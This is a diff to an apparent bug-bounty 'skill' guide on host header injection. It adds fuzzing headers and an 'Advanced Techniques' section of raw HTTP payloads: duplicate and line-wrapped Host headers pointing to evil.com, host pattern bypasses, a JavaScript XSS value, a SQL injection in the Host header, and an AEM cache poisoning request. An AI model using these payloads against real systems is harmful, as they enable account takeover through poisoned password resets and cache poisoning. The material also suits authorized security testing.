@@ -1,7 +1,7 @@
 ---
 name: hunt-host-header
 description: Hunt Host Header Injection — password reset poisoning → ATO, cache poisoning via unkeyed host, X-Forwarded-Host injection, SSRF via Host header, routing-based SSRF, OAuth redirect_uri poisoning. High to Critical when it leads to ATO or mass cache poisoning.
-sources: hackerone_public
+sources: hackerone_public, github
 ---
 
 # HUNT-HOST-HEADER — Host Header Injection
@@ -101,7 +101,7 @@ curl -s "https://$TARGET/oauth/authorize?response_type=code&client_id=app" \
   -H "Host: evil.com" | grep -i "redirect"
 ```
 
-### Phase 5 — Header Fuzzing (Param Miner)
+### Phase 5 — Header Fuzzing
 ```bash
 # Headers to test
 HOST_HEADERS=(
@@ -113,6 +113,9 @@ HOST_HEADERS=(
   "X-Original-URL"
   "X-Rewrite-URL"
   "X-Override-URL"
+  "X-Client-IP"
+  "X-Remote-IP"
+  "X-Remote-Addr"
 )
 
 for HEADER in "${HOST_HEADERS[@]}"; do
@@ -122,6 +125,51 @@ for HEADER in "${HOST_HEADERS[@]}"; do
   echo "=== $HEADER ==="
   echo "$RESULT"
 done
+```
+
+### Phase 6 — Advanced Techniques
+
+**Duplicate Host header:**
+```
+GET /forgot-password HTTP/1.1
+Host: vulnerable.com
+Host: evil.com
+```
+Some servers (Nginx default, Tomcat) use the first; Apache uses the second. See which one the app honors.
+
+**Line wrapping (space before Header):**
+```
+GET /forgot-password HTTP/1.1
+ Host: vulnerable.com
+Host: evil.com
+```
+The space-prefixed Host acts as a continuation marker, making the second `Host:` the effective value.
+
+**Absolute URL:**
+```
+GET https://vulnerable.com/forgot-password HTTP/1.1
+Host: evil.com
+```
+When an absolute URL is used in the request line, some proxies pass the Host header verbatim.
+
+**Host header pattern bypasses:**
+```
+Host: vulnerable.com.evil.com
+Host: evil.com/vulnerable.com
+Host: vulnerable.com?.evil.com
+Host: javascript:alert(1);            # XSS in debug/error modes
+```
+
+**Host header → SQLi:**
+In some DB-driven virtual hosting resolvers, the Host value is unsanitized and passed directly into SQL queries. Test:
+```
+Host: vulnerable.com' OR '1'='1
+```
+
+**AEM /api.json cache poison:**
+```
+GET /api.json HTTP/1.1
+Host: , X-Forwarded-Host: evil.com
 ```
 
 ---
